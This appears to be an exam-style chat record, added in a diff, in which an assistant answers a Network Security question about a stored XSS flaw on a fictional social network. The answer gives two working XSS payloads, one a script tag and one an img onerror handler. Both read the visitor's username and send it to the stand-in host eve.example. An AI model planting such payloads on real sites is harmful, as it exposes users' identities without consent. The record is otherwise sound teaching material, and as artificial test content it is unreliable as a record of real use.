@@ -1,0 +1,14 @@
+[
+  {
+    "role": "system",
+    "content": "You answer exam questions. You cannot run tools, execute code, or write files. Reply only with the exact content of the answer file that the instructions ask for, in the format they ask for (e.g. Markdown or JSON). Your reply is saved verbatim as that file."
+  },
+  {
+    "role": "user",
+    "content": "You are taking a written university \"Network Security\" exam.\n\n# Topic: Cross Site Scripting (XSS) (7 points)\n\n## Problem context\n\nfriendly.com is a social network website with the following properties:\n- A user cannot know who visited his profile.\n- When a user logs in, his username is displayed for him at the corner of the page.\n- The logout button leads to friendly.com/logout which logs the user out.\n\nEve, a malicious and curious user, discovered that she can include HTML content in the *about me* section of her profile page that is displayed to users who view her profile.\n\n## Question A: Privacy Violation (2 points)\n\nHow can Eve discover the usernames of the users visiting her profile?\n\n## How to submit\n\nWrite your complete answer to `/app/answers/A.md` in Markdown (LaTeX or Unicode math is fine). Give rigorous reasoning for each claim, as in a written exam. Only this file is graded.\n"
+  },
+  {
+    "role": "assistant",
+    "content": "```markdown\nEve exploits the stored XSS in her \u201cabout me\u201d section. She places a script in her profile that is executed by every logged-in user who views it:\n\n```html\n<script>\n  const name = document.querySelector(\".username\").textContent; // selector found by Eve from friendly.com\u2019s HTML\n  new Image().src =\n    \"https://eve.example/collect?u=\" + encodeURIComponent(name);\n</script>\n```\n\nIf `<script>` tags are filtered but other HTML/event handlers are allowed, an equivalent payload is:\n\n```html\n<img src=x onerror=\"\n  new Image().src='https://eve.example/collect?u='+\n  encodeURIComponent(document.querySelector('.username').textContent)\n\">\n```\n\nWhen a logged-in victim visits Eve\u2019s profile, the payload runs in the victim\u2019s browser in the `friendly.com` origin. Therefore it can read the victim\u2019s own username from the corner of the page, even though that username is not otherwise visible to other users. The script then sends the username to Eve\u2019s server as a query parameter. Eve\u2019s server logs each request, so Eve learns the usernames of the users who visited her profile. The outbound request to Eve\u2019s server is allowed because the same-origin policy restricts reading responses from another origin, not sending requests to it; using an image avoids needing CORS at all.\n```"
+  }
+]
